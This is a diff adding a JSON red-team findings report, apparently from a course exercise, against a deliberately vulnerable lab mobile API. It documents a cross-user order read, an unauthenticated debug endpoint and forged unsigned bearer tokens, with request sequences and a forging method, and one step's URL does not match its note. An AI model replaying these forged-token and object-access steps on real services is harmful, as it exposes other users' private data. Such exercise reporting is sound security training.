@@ -1,0 +1,378 @@
+{
+  "schema_version": "1.0.0",
+  "generated_at": "2026-12-25T15:51:47.838866+00:00",
+  "producer": {
+    "course": "CNC 418",
+    "tool": "ARTEX-CNC418-RedTeam",
+    "version": "1.0.0"
+  },
+  "exercise_run_id": "EX-2026-PL-T4",
+  "task_id": 4,
+  "secrets_redacted": true,
+  "finding_count": 3,
+  "chain_count": 2,
+  "findings": [
+    {
+      "finding_id": "RED-T4-F0010",
+      "artex_finding_id": 10,
+      "task_id": 4,
+      "exercise_run_id": "EX-2026-PL-T4",
+      "target_asset": "pl-mobile-lab-vulnerable",
+      "title": "BOLA on /v1/mobile/orders/{order_id}: cross-user order read (V11)",
+      "summary": "/v1/mobile/orders/{order_id} performs no object-level authorization: user alice's mobile Bearer token successfully reads bob's private order PL-202 (HTTP 200 with full order contents including the \"Bob private order\" delivery note), while the same request through /control/v1/orders/PL-202 is denied (HTTP 404 \"Order not found\"). Measured: 1 of 1 cross-actor read succeeded on the mobile route, 1 of 1 denied on the control route.",
+      "severity": "high",
+      "cwe_id": "CWE-639",
+      "rule_id": "ARTEX-CWE-639",
+      "stride_category": "Information Disclosure",
+      "mitre_technique_id": "T1078",
+      "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:L/A:N",
+      "exploit_status": "verified",
+      "poe_level": 3,
+      "evidence_digest": "edbd1862da126910",
+      "verified_poc": {
+        "reproducible": true,
+        "evidence_count": 4,
+        "curl_header_hint": "X-Exercise-Run-ID: EX-2026-PL-T4",
+        "exchanges": [
+          {
+            "role": "proof",
+            "position": 0,
+            "method": "GET",
+            "url": "http://172.27.0.6:8002/v1/mobile/orders/PL-202",
+            "status": 200,
+            "content_type": "application/json",
+            "note": "alice's mobile Bearer token GET /v1/mobile/orders/PL-202 -> 200 with bob's order data (cross-actor BOLA success)",
+            "snapshot_id": "16e618d8e13dcafbde7ec11bebea4d0056f69b13dbfca878717d19cf675163ff",
+            "source_traffic_id": "1798212174-0011",
+            "req_head_preview": "enc:v1:GyrdndkRbuX98ISoOdVIenpbiUXAiAL79gdi044jMYDneivHd66yR3bNbHMjXKL9Oo4divOwzg6QesHhVddWvvnsTzqYK9SG8CUu+K9EVX539U4yODsmfRGfIP3uGYIEuCjEDRl2Vx9MsvTJbx4VTUDYlxFA6lUtjOj/Lg/7KlFHw9ogjw4N7Z20VPMFV20TGzCEO6lSpos1afk263Wdrn1Y9D7rOx5+e93dK6CwCDHbxTTzVT0y1N2W7r+4Pz/hXZ3TLQ5hQKn+gXOJ1mFGRF9+bsbCyN3U8qEpY+p2UkXyy2g9WojpJjiYMFxWoIuivwHycARgUyEts3ttOvOd6pnQj83giX+tlEJs",
+            "resp_head_preview": "enc:v1:EJkfpLjsOmluofJp/QcJl9X6+CkUan2myExHEb1kFuyXf7pdKG0fmMs1gD0hGu+jls703hWQ1QD3110zPwWzKiCE1WGu8uTl+x8L+FFcYgAirizerh7QjNhZBfdUmY7ENZK46pvC2Zv50qIbR0l4RjHpDOYsFbM6DBmClB5E/gS9CACwbSv1oTKWKg0Yhb+YqkGEKICCIvEvNTmElSeqAcsRDxUgGtRe8vtoro2bqIRf+bSR9A6EN6jOiRmyDbHGz3xwuCtIwIjgCdXiAC0mXisEOubWooQK",
+            "req_hash": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+            "resp_hash": "e379ce873dae0308d463e8bdc72ba52d7604b5b33f46e10ca482bb7881c71bdd"
+          },
+          {
+            "role": "proof",
+            "position": 1,
+            "method": "GET",
+            "url": "http://172.27.0.6:8002/control/v1/orders/PL-202",
+            "status": 404,
+            "content_type": "application/json",
+            "note": "alice's control token GET /control/v1/orders/PL-202 -> 404 Order not found (hardened route denies same object, showing the protection being bypassed on /v1/mobile/*)",
+            "snapshot_id": "d710184b19d291c08485ca9e39261908637c9971380d6e82bda0c032791e3078",
+            "source_traffic_id": "1798212207-0013",
+            "req_head_preview": "enc:v1:MdDnIHrXC8nvDuUqanmyxmhd0DkkHkpvfaMkgRH8lUPvBF7L1naPIJSJIjeRx3Pq58pHGgA5Vi26ZdHql67D2+k5WdIr7lSOBTAy8GnSy0pHbOx7IQxHv6JXS22BDUbUxeA4iPxA8tJW+gMeE+2yqXVJDn62vASGxtJ5dxgmg88mSpXSkMAtq6Du6tXSC7xzgCHKL6UvJJvQa+Uf3NIKZaXhSouwpFQXkZ/qNdbL3Hn6C5yBoodj2KAWEJ7Si7KG+Q5E3nwPy+6f4C969W3iuPtAuw9cFb3Qd+OTAALAF8CDEa9wR9pG",
+            "resp_head_preview": "enc:v1:ibVFhfF4XVq0rfwTci3Zcv93Xn7FD7r/LMwTlVyTqRQH4WzTsskZ2W5ZcW7K5DV89ifBqwYc3a9T6qX35zFP62ud1+eQ8o1EBOpsBtaXZ+7Ioc1I25Gitnhj2TbBXb09hd0H0d1jHGCiKR7ZTYC3PMdcYx5gozHp77faRzboI2Nc4UVNcvgQHI66ZqHH7jGiIpwDir+LaEcjSjp2RYCx1i8npAUOYb+ls9NcafXHhRvkOee+R659PkCUcpvPhpPnYnRIhZYU8R8Jb3yBTIbMGqJSo5UsTZI=",
+            "req_hash": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+            "resp_hash": "9a01990895802a4231143c70f777189a0b4780431107b882ca8735fcb4b07e8a"
+          },
+          {
+            "role": "baseline",
+            "position": 2,
+            "method": "GET",
+            "url": "http://172.27.0.6:8002/v1/mobile/orders/PL-101",
+            "status": 200,
+            "content_type": "application/json",
+            "note": "alice reading own order PL-101 via mobile (200, expected success control)",
+            "snapshot_id": "b0325fc5f7469d55c5155ad7204b0cb80846aac4de71aa7cd26ffdd804a429f5",
+            "source_traffic_id": "1798212207-0015",
+            "req_head_preview": "enc:v1:FfdU9LVU8WVitQGPhoMB7hJ+unAnRDUaDFkVNSsAlBOLxlJ8JfSxWd2lHWl2KH7MR5ToOvja6HZVc3guqiywhSdMqFgurOLVXzjMSUY/hslbxjyEoMbeL95JXMemWhtkmP4G85KT1lnl5pk0RxyZ/XnTbVE6jczW0ZIH3Xv5QEVtDni8Vwz3tUVJBHNc9UBVV3XQ7ZKG86tyTGNFG6zqQCsqeODWawukHfYJfDvNn/M5jcLGumXatSXsDBwpcSNU1kQO4H0ujpm7yqk+jCsneHqk2ycnTJ5fCjjXdfQTEt4YaohSznO4FT0pl0lYKLs3EaNxZRTs4RTk24yc65XOPtnaVpKHjMfklWD5",
+            "resp_head_preview": "enc:v1:LC4bsAqvs82/AKyDME5GxJXqXTc9+eXi8431ge4QsXjvROKsRmHsVUXBRch9dvYfEXf5rgIIBLzBzHph+Ap8SUoJ6odIAl9XsXc3MqLft/QcX6D7bjPu2FV/WyS84y8xMC6TLLVs36P9RH4n/a1FEtF9uglunhvnibNXa5M3BY5IL4Yp40EelEeZvt7/DVcBtJNKEPPxylYqwEKtSMXVlW+qfQ1+uc4bm2C1NCdWC238JIPbEjmvRh1qAeD0RoykHpTKhumDpYF6E905KifjXEK5kyPueAjj",
+            "req_hash": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+            "resp_hash": "4bbe3e5362d090eee0a343737b817b67e1a7ad1c2386288bcdd7704f30dcabd0"
+          },
+          {
+            "role": "baseline",
+            "position": 3,
+            "method": "GET",
+            "url": "http://172.27.0.6:8002/control/v1/orders/PL-101",
+            "status": 200,
+            "content_type": "application/json",
+            "note": "alice reading own order PL-101 via control (200, expected success control)",
+            "snapshot_id": "a93d67b5eeed72213d34f1fa4ff68a7190634a58cc3d529dafcf2e3ff3554783",
+            "source_traffic_id": "1798212207-0014",
+            "req_head_preview": "enc:v1:Tjy9hpKKFbUwwHfcz7Rwruyw832a2+XeFpYqZvnWjjY1/i9Bz3d/pyqMTbGIwjI/8vqzsaqvNPUqGGWjd4AmaBklbtvbpSDhoe3sxZ04Q60DIytfjC721msDqB4XXUxrPvgUmOiAWoOboxfFQAh8K8bfBhtVgnhbYDunS7DEyfRiUVIQow3xHNYesrdyX/EfeGYLhsWCT83g+HBrWfgq7Cj60cQIRG6OwaFd7UiLgmJGSB6tatZhAeUvEK9X0AgTim7jbNAuuTKWw/ST0s0OjEZuC/qz7VRxE+KNzlksH/bkydK4PyIy",
+            "resp_head_preview": "enc:v1:WlZDbFcyGD1kSNnWV8L6iR9q57FzNvB7DXa1If++NjwdV8bHtCvTFrQSvAoMSS8fG1ERiEBT+wWcIVY01RHefaN//HVi7WcPbU/mXnv0AJlTBW1Fr0JQEY5lZFNb4CJBLsvlm4o+0GN9CCXRddp4PzOpTmSEZs5slBrFeQpAe3Lcp9VidMt5qiy317bB051QWGIJiY5IogPrNtI8n8IpC0dac4LBQCg/oZTDYirWl/54qMqVslzfLDnwZ8PHtfQYlPkewghAFfyHhxh0BgSyCktiysnehIQ=",
+            "req_hash": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+            "resp_hash": "b7c51a2405444367ef513235c60e85866d3bd92e11a0fa62679e05da3c79ad97"
+          }
+        ]
+      },
+      "chain": {
+        "chain_id": "CHAIN-RED-T4-F0010",
+        "is_multi_step": true,
+        "parent_finding_id": null,
+        "step_count": 4,
+        "steps": [
+          {
+            "step_number": 1,
+            "role": "proof",
+            "phase": "exploitation_proof",
+            "method": "GET",
+            "url": "http://172.27.0.6:8002/v1/mobile/orders/PL-202",
+            "status_code": 200,
+            "note": "alice's mobile Bearer token GET /v1/mobile/orders/PL-202 -> 200 with bob's order data (cross-actor BOLA success)",
+            "snapshot_id": "16e618d8e13dcafbde7ec11bebea4d0056f69b13dbfca878717d19cf675163ff",
+            "response_sha256": "e379ce873dae0308d463e8bdc72ba52d7604b5b33f46e10ca482bb7881c71bdd"
+          },
+          {
+            "step_number": 2,
+            "role": "proof",
+            "phase": "exploitation_proof",
+            "method": "GET",
+            "url": "http://172.27.0.6:8002/control/v1/orders/PL-202",
+            "status_code": 404,
+            "note": "alice's control token GET /control/v1/orders/PL-202 -> 404 Order not found (hardened route denies same object, showing the protection being bypassed on /v1/mobile/*)",
+            "snapshot_id": "d710184b19d291c08485ca9e39261908637c9971380d6e82bda0c032791e3078",
+            "response_sha256": "9a01990895802a4231143c70f777189a0b4780431107b882ca8735fcb4b07e8a"
+          },
+          {
+            "step_number": 3,
+            "role": "baseline",
+            "phase": "reconnaissance_baseline",
+            "method": "GET",
+            "url": "http://172.27.0.6:8002/v1/mobile/orders/PL-101",
+            "status_code": 200,
+            "note": "alice reading own order PL-101 via mobile (200, expected success control)",
+            "snapshot_id": "b0325fc5f7469d55c5155ad7204b0cb80846aac4de71aa7cd26ffdd804a429f5",
+            "response_sha256": "4bbe3e5362d090eee0a343737b817b67e1a7ad1c2386288bcdd7704f30dcabd0"
+          },
+          {
+            "step_number": 4,
+            "role": "baseline",
+            "phase": "reconnaissance_baseline",
+            "method": "GET",
+            "url": "http://172.27.0.6:8002/control/v1/orders/PL-101",
+            "status_code": 200,
+            "note": "alice reading own order PL-101 via control (200, expected success control)",
+            "snapshot_id": "a93d67b5eeed72213d34f1fa4ff68a7190634a58cc3d529dafcf2e3ff3554783",
+            "response_sha256": "b7c51a2405444367ef513235c60e85866d3bd92e11a0fa62679e05da3c79ad97"
+          }
+        ]
+      },
+      "discovered_at": "2026-12-25T15:24:37.569185+00:00"
+    },
+    {
+      "finding_id": "RED-T4-F0011",
+      "artex_finding_id": 11,
+      "task_id": 4,
+      "exercise_run_id": "EX-2026-PL-T4",
+      "target_asset": "pl-mobile-lab-vulnerable",
+      "title": "Unauthenticated exposed internal debug endpoint /v1/mobile/internal/debug",
+      "summary": "GET /v1/mobile/internal/debug returns HTTP 200 with full internal debug JSON to a request carrying no authentication credentials — exposing backend design (unsigned base64 JSON tokens), full route list, internal upstream service URLs, and demo order IDs.",
+      "severity": "medium",
+      "cwe_id": "CWE-200",
+      "rule_id": "ARTEX-CWE-200-API",
+      "stride_category": "Information Disclosure",
+      "mitre_technique_id": "T1190",
+      "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:M/I:N/A:N",
+      "exploit_status": "verified",
+      "poe_level": 3,
+      "evidence_digest": "a9c8e3c70d896f43",
+      "verified_poc": {
+        "reproducible": true,
+        "evidence_count": 1,
+        "curl_header_hint": "X-Exercise-Run-ID: EX-2026-PL-T4",
+        "exchanges": [
+          {
+            "role": "proof",
+            "position": 0,
+            "method": "GET",
+            "url": "http://172.27.0.6:8002/v1/mobile/internal/debug",
+            "status": 200,
+            "content_type": "application/json",
+            "note": "Unauthenticated GET to internal debug endpoint; HTTP 200 with debug JSON body, no credentials in request",
+            "snapshot_id": "24ef3508e3094d38931d74009ba370619bd9ebd4d93c759f1ae2d41bc5b4482d",
+            "source_traffic_id": "1798212383-0017",
+            "req_head_preview": "enc:v1:yfKHz5oCYCBlUID06oSPbxZ8aVTXCUF49oCO05NiV+OQMo9Bx00axhpy/0jmiCCGj4mK+waA9mf53GoOCkQF7sXEnRJ4lijmx2GhLff18ib/IgacTrrK1SUUBZGq",
+            "resp_head_preview": "enc:v1:7k0Hnj2F+jArmglTonFXhP7ZNpPLl1HH3wfxqJmMxwl61HwfqdGyGjIsp60fvnqQ6jBecGNuPRU6YuXsmj1tqqCQcB2WcPM6h1dvjYO2UG5xtmg1DGPf1RZWf7OehH8dpEz55hS/cpqtPfG/CxCdv1+C5cpZ11fYFWdD2EbtDkUM4jD4pdB7mylY9kg4cTn4A2TjwUJSBYonoD21cY86S5fF5sThLGQ8tDuuv3L9pBmVFO8A2VhegV68/jDyy7e/DbjY4HMFJBWAwxWuFv7fFhUjCvGk6enkLIwbCy+kDPy04iUW1lEhdA==",
+            "req_hash": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+            "resp_hash": "2fa04323f3729a78f6d53c8d60c8c0b04397d46751f33a35cfbee192e2941213"
+          }
+        ]
+      },
+      "chain": {
+        "chain_id": "CHAIN-RED-T4-F0011",
+        "is_multi_step": false,
+        "parent_finding_id": null,
+        "step_count": 1,
+        "steps": [
+          {
+            "step_number": 1,
+            "role": "proof",
+            "phase": "exploitation_proof",
+            "method": "GET",
+            "url": "http://172.27.0.6:8002/v1/mobile/internal/debug",
+            "status_code": 200,
+            "note": "Unauthenticated GET to internal debug endpoint; HTTP 200 with debug JSON body, no credentials in request",
+            "snapshot_id": "24ef3508e3094d38931d74009ba370619bd9ebd4d93c759f1ae2d41bc5b4482d",
+            "response_sha256": "2fa04323f3729a78f6d53c8d60c8c0b04397d46751f33a35cfbee192e2941213"
+          }
+        ]
+      },
+      "discovered_at": "2026-12-25T15:27:56.585045+00:00"
+    },
+    {
+      "finding_id": "RED-T4-F0012",
+      "artex_finding_id": 12,
+      "task_id": 4,
+      "exercise_run_id": "EX-2026-PL-T4",
+      "target_asset": "pl-mobile-lab-vulnerable",
+      "title": "Unsigned base64-JSON Bearer tokens accepted by /v1/mobile/* while /control/v1/* rejects them",
+      "summary": "/v1/mobile/* Bearer authentication is a plain base64url(JSON) scheme with no signature, expiry, or secret validation: a completely forged bob token minted offline (never issued by the server) is accepted with HTTP 200 — the server's own response reports token_verified:false — and returns bob's private order, while the same forged token against /control/v1/* is rejected with 401 \"Sign in again\".",
+      "severity": "high",
+      "cwe_id": "CWE-345",
+      "rule_id": "ARTEX-CWE-345",
+      "stride_category": "Spoofing / Elevation of Privilege",
+      "mitre_technique_id": "T1550.001",
+      "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N",
+      "exploit_status": "verified",
+      "poe_level": 3,
+      "evidence_digest": "4913f8939715c836",
+      "verified_poc": {
+        "reproducible": true,
+        "evidence_count": 5,
+        "curl_header_hint": "X-Exercise-Run-ID: EX-2026-PL-T4",
+        "exchanges": [
+          {
+            "role": "supporting",
+            "position": 0,
+            "method": "POST",
+            "url": "http://172.27.0.6:8002/v1/mobile/login",
+            "status": 200,
+            "content_type": "application/json",
+            "note": "POST /v1/mobile/login as alice returns the real token; base64url(json.dumps(decoded)) reproduces it byte-identically, proving the exact server serialization (no signature segment, no padding)",
+            "snapshot_id": "6e380be0863e4988ebae543d8d565dcb5ebcd7a6008e08f3882b3b676dbaa08e",
+            "source_traffic_id": "1798212404-0018",
+            "req_head_preview": "enc:v1:yCyXBkTNaMO0zPdunr4d1ZTF9HAHvEQr49jGrnw/KTKxeaOpTwlXx+JYFWdZZScCuhO1jbpb9mRdqtZWrSyvqIALowo3O7GY7FfwiGJf85D4lBr9t17F+2K3LDygmhtfi7HV/KrhzRJzPgajiZjQK9L9EblriTLesIzuX3hjgZJEnpZzq6vtyW4OKBkhDc7xM224LAgxQRYRCNEdVPHXNHqRULFYNNJAB+k7UaEIZTNIjkerpNld50cN6ha0RoBjuip7TtdMCrU9JFL94OYB",
+            "resp_head_preview": "enc:v1:cFPuWZrWZHCqfqMcMBeu/K2pR3L4jCVfZOlALcHq2+m+5swtoe5iYbo8/DXP20oXCjRAZo75uQ7KMqQNw0xnSlJpe7QKlP27ZnyjTPeuPw/2y3mqhJFVkM23v5EO21ou12f1embnVEK/NmlBh7V+ToGazCbkeH1NPMJrnyx7GfvjPurzAvqfj+Zee0yyEUt+VdrCWHRYopK2C7nyJIxjBP1r7Zpz9Mk9A1lNAh3HqO6jWs2c8BOuVjdwwhdQqQrTZriK6zLgJ3xLZVTia+/tJhagBLvvN09i",
+            "req_hash": "0dadc261779a596cb33fd2b0cb706ccd81d9f95c43ae1d93c1743b18de11a38a",
+            "resp_hash": "40f5019656484e9fae98291902537df661d2286490c903725320fabb50a8ab0c"
+          },
+          {
+            "role": "proof",
+            "position": 1,
+            "method": "GET",
+            "url": "http://172.27.0.6:8002/v1/mobile/profile",
+            "status": 200,
+            "content_type": "application/json",
+            "note": "GET /v1/mobile/profile with the FORGED bob token -> 200, profile of bob, token_verified:false (server confirms no signature check)",
+            "snapshot_id": "abd850d5334bb622a5f5beebf15d2b0aeeeedde645d2138980ef02f1d46c9ebf",
+            "source_traffic_id": "1798213172-0030",
+            "req_head_preview": "enc:v1:OatxPPeHe5asGEY0E8OxSFdqPvFQ4xq5fEcwsq6IkVEoFKGQjjR40nPPeRmEMH1/oAyBFZkfUF3/UIEzdKBxjTHadIPUp+gybn3vr2VkbJEPPXDcbLyQ7/0ia8JBOBa9vWHqiqtdxtKsXhYxj9K0nYb6lUo+I2DJlJ7z3sC/p6nidL8eIdqcYTM3j3LUuyuJ41tfLVnfpewACfJpFMDoTR/GJegNPa4nclJCxR1cD5wo4vmmo2MouDpQuGlMAjRTEeq3AMB055Bm8Dft3kkZEVU+j8MyPbiA5HMhuAP9mC5Db01UEBkVDDrTKJHC9/EsB/L2GD6osQH5d72i8o2cm//ifTlEnqGpTxqVlDy/",
+            "resp_head_preview": "enc:v1:Phn9lPDWVHhisWa1mWMozcz2d7MLZX8idnCnV9knHTvKx50yIzRpmnoc1Q7I6LqJrU0GXEJwPVIxEwcEkOjA9DvNvmi1rkWd1SKq8ugvFbbzTDhSw329ThX/gwL4CtsjxwENavnHuD600VRIX5N8wPaKgz4L/qwWStVB0s5UauoSBUqiHZvpFQReFxCXp7MSOkHKxJfTQzFXIkTQHr7GmPrsZg1i4a3a7mpokAlweqC+oS8283e6FjDFjk2WVfHpDi2hSSXd135i0r0c8iuvkV5WSHvMKOU=",
+            "req_hash": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+            "resp_hash": "123e7487267226212e776e5917565233d337d2840bc90a6fd41209bccccf3267"
+          },
+          {
+            "role": "proof",
+            "position": 2,
+            "method": "GET",
+            "url": "http://172.27.0.6:8002/v1/mobile/orders",
+            "status": 200,
+            "content_type": "application/json",
+            "note": "GET /v1/mobile/orders with the same forged token -> 200, returns bob's private order PL-202 including the 'Bob private order' delivery note",
+            "snapshot_id": "047b187c02023dfde8b0b0670037931bf918d5536aea1b017c54988a29583235",
+            "source_traffic_id": "1798213172-0031",
+            "req_head_preview": "enc:v1:OnRaQwdDhZNs32cUF/xUzCtNqZ8CQAgZ16qgVJZrZ4q7HeEeQ/7IKql5LTpHXLJVQx2VuBFOAVtvNmxQNEF24ri6E+h44SgTYhjtm42RMNBvxgHiOT7qA3956amy19+lT36MWQDqjx7u5pPP54/suI3l5txPPhFbVPBGvgOyWDw9+z4Cw3R83Rm7KCPDmOPqQdtZrPKQFznM27DtpRmW0X2IB2uLPIXqtIPBRMbhHkubq/d9EM3ndpqHc/KOifL64dgXzD+n0SOOXXReaq2Iq3ANh70GCX8KRvcLJpK9JGJyEWdPZ61WoBryu5yDZufL8oaPcb3EdXV9eNXOkuXh9a9xJs7aQoSKFWTWQRY=",
+            "resp_head_preview": "enc:v1:cwrsPQr+wTEgwN9Ldf+SENmYQwla/orUgYYqjtTG0MP2oYB5FMSawBIuS+8BlP4oZWC2skwq3zORdxvcxkJGbxh76boCA6/yn8+/kDjsiUs+led3wXCR08pKe2O4GPgrtEFQBOfyuJVP8wIo6wEHSOipL7Ufe8Pk01t/noQ5WwrEIAgszdA0jKPcrWcxOD7/wXm2yP78kRwQS5+tqoXGPmL0rvy9n5S7OIZ2exIZD6CCQagGN8bzKCQBhhX3rEO0CKSuxPrK1WsVCp0ADKCIvXTPan7xYtTE",
+            "req_hash": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+            "resp_hash": "04a4e6b913fcf7750b8a3ad22095bfa99bb0b5017f47cb722e1317a6663cefc5"
+          },
+          {
+            "role": "proof",
+            "position": 3,
+            "method": "GET",
+            "url": "http://172.27.0.6:8002/control/v1/orders",
+            "status": 401,
+            "content_type": "application/json",
+            "note": "GET /control/v1/profile with the same forged bob token -> 401 {error: Sign in again}: control route enforces a proper validation the mobile route lacks",
+            "snapshot_id": "689d551e23db8cbd1a38fe0d9caf24db283252182ebae5205e5cda657ed097f9",
+            "source_traffic_id": "1798213172-0033",
+            "req_head_preview": "enc:v1:9UIgAVFV4OVE21uWp1U+6Y1fA+jD3cs97jz34UeVadAvI0D9ywf9UT/ud8GWla0PVz0zQSrGkhvLAhdMbtjaFPpc+mTJrs9SV0cFpuiWV11tixqL6Qk7Xmh6K/lyTP6EEd68zPEX6S2MNDCJAQrGqnjz859RyJ4LYOvljUS5gWbMqyXXWRtPxEu3DGIIRWD10y+l1D0uOh8tHbem2T1ZgFwjJI67lChzmV7S6giu4QMXdFtokqvXzA2SB6XCpA2hmqYuwYIchSVXREYjCo8lpVW7EDLCFX/W7uhjOlDSBuqhAk0bApceq/NQ15CzZRSSFsfBN/2z+k71ez9Tv01mQvtIT2leTUfmS/Mz0VIi",
+            "resp_head_preview": "enc:v1:I0eqq9Mc0/K0t8UnU7VJ8q4fwF/I2Mf/8ZPqSNFcNIciQDEIyr7JkeeKFOckgvXS52MRWtRccU472qcaEzh6HUfmXdx1/DWr9R5BuNzI2SyiKD/E11RQ5Ez5dAFN8FDeYCXee8M86I713oBKa+WmY2hj1gKJ2xfNSqTS6l6+g9UWYUJKseyxXq50bGbxoRvNgP+AQSBACdlIHWvO9pYltQpr0X5M9/gEjc0TapkS4rSs7ZcKlh+Az4EZZjzaW5hIR23YfFRxFSGg6KprxVG2kuzXhf/UFJo=",
+            "req_hash": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+            "resp_hash": "bbd899a8c50337300f17f7401fc5b43144d576dc65cb9f61c8cc42aa5abd7e24"
+          },
+          {
+            "role": "verification",
+            "position": 4,
+            "method": "GET",
+            "url": "http://172.27.0.6:8002/v1/mobile/profile",
+            "status": 200,
+            "content_type": "application/json",
+            "note": "GET /v1/mobile/profile with a forged ALICE token that is byte-identical to the real server-issued token -> 200: proves offline forging exactly matches server serialization (control that forged==real)",
+            "snapshot_id": "9c9fae6416ca9b46f8b5af8866fd9c85aa7583bba5ff3f4bddbe9f3346ba2cf5",
+            "source_traffic_id": "1798213172-0034",
+            "req_head_preview": "enc:v1:KHAAPYnWFmFpDbQYW91CZA7Uh5XR2+t3dPOj71c5aZw5CnMasfy8vU6irvFllDk7W4x8lyCOfXdqYQ3AxcJAXmDjFoaNVFJ04K7Uhfk/Rg7SqAOR9sP7iADQftI/VPlGuDEE6v6XWg7NWRb0vVisnJMkQT3skjnkI3tFCb3tNoPdlt+VsKtnw+j0kIkSZ9LJ65XnjaukB0gJAgwMnPKqUOLEbrDfDDph0wvIyEyU8LWfsa69ZwWiTUOm4MvikaLZTc1xIzlJVqXvu/92JYjXppcjQP8dh4Gja9r8Ew4XwwqK5p5q1YqIqt4vXnr2yhRReGg7tXid91n6fm66UBJLRpn2jGS1Cd8zR+Ns1Nc9roo=",
+            "resp_head_preview": "enc:v1:cagg2XpVzW5sI6oM0Ak2Z7N+0Lza8+sO+xT5kN2s6Do5tZMCPEugW6BS70WGuA/TBPmZSPqK56trXEj/r4i+2G1MSJ+G1z5QrxJKKPRlEZrr64W1S63yBjEWXF9Ho2qBRiqjoNf5Q7d53H9T+IzarkuPYsIeoueoPOKWR9gosC1hLvF1L0x9zaEipV/KE7T4DWudQ2ZgEyRzaqSpWzRXsRqQrdnWc+0XWeytfVawk9nHr3kCgwgHv5BYXCDd9CKzLK7NlNs6vTlcZwuJ/QRrEB+8gncVjfg=",
+            "req_hash": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+            "resp_hash": "3522983952360893b66c0637c3ccc2a887b0f98e5df1f7789bf332927b3807aa"
+          }
+        ]
+      },
+      "chain": {
+        "chain_id": "CHAIN-RED-T4-F0012",
+        "is_multi_step": true,
+        "parent_finding_id": null,
+        "step_count": 5,
+        "steps": [
+          {
+            "step_number": 1,
+            "role": "supporting",
+            "phase": "supporting_observation",
+            "method": "POST",
+            "url": "http://172.27.0.6:8002/v1/mobile/login",
+            "status_code": 200,
+            "note": "POST /v1/mobile/login as alice returns the real token; base64url(json.dumps(decoded)) reproduces it byte-identically, proving the exact server serialization (no signature segment, no padding)",
+            "snapshot_id": "6e380be0863e4988ebae543d8d565dcb5ebcd7a6008e08f3882b3b676dbaa08e",
+            "response_sha256": "40f5019656484e9fae98291902537df661d2286490c903725320fabb50a8ab0c"
+          },
+          {
+            "step_number": 2,
+            "role": "proof",
+            "phase": "exploitation_proof",
+            "method": "GET",
+            "url": "http://172.27.0.6:8002/v1/mobile/profile",
+            "status_code": 200,
+            "note": "GET /v1/mobile/profile with the FORGED bob token -> 200, profile of bob, token_verified:false (server confirms no signature check)",
+            "snapshot_id": "abd850d5334bb622a5f5beebf15d2b0aeeeedde645d2138980ef02f1d46c9ebf",
+            "response_sha256": "123e7487267226212e776e5917565233d337d2840bc90a6fd41209bccccf3267"
+          },
+          {
+            "step_number": 3,
+            "role": "proof",
+            "phase": "exploitation_proof",
+            "method": "GET",
+            "url": "http://172.27.0.6:8002/v1/mobile/orders",
+            "status_code": 200,
+            "note": "GET /v1/mobile/orders with the same forged token -> 200, returns bob's private order PL-202 including the 'Bob private order' delivery note",
+            "snapshot_id": "047b187c02023dfde8b0b0670037931bf918d5536aea1b017c54988a29583235",
+            "response_sha256": "04a4e6b913fcf7750b8a3ad22095bfa99bb0b5017f47cb722e1317a6663cefc5"
+          },
+          {
+            "step_number": 4,
+            "role": "proof",
+            "phase": "exploitation_proof",
+            "method": "GET",
+            "url": "http://172.27.0.6:8002/control/v1/orders",
+            "status_code": 401,
+            "note": "GET /control/v1/profile with the same forged bob token -> 401 {error: Sign in again}: control route enforces a proper validation the mobile route lacks",
+            "snapshot_id": "689d551e23db8cbd1a38fe0d9caf24db283252182ebae5205e5cda657ed097f9",
+            "response_sha256": "bbd899a8c50337300f17f7401fc5b43144d576dc65cb9f61c8cc42aa5abd7e24"
+          },
+          {
+            "step_number": 5,
+            "role": "verification",
+            "phase": "deterministic_verification",
+            "method": "GET",
+            "url": "http://172.27.0.6:8002/v1/mobile/profile",
+            "status_code": 200,
+            "note": "GET /v1/mobile/profile with a forged ALICE token that is byte-identical to the real server-issued token -> 200: proves offline forging exactly matches server serialization (control that forged==real)",
+            "snapshot_id": "9c9fae6416ca9b46f8b5af8866fd9c85aa7583bba5ff3f4bddbe9f3346ba2cf5",
+            "response_sha256": "3522983952360893b66c0637c3ccc2a887b0f98e5df1f7789bf332927b3807aa"
+          }
+        ]
+      },
+      "discovered_at": "2026-12-25T15:41:01.7436+00:00"
+    }
+  ]
+}
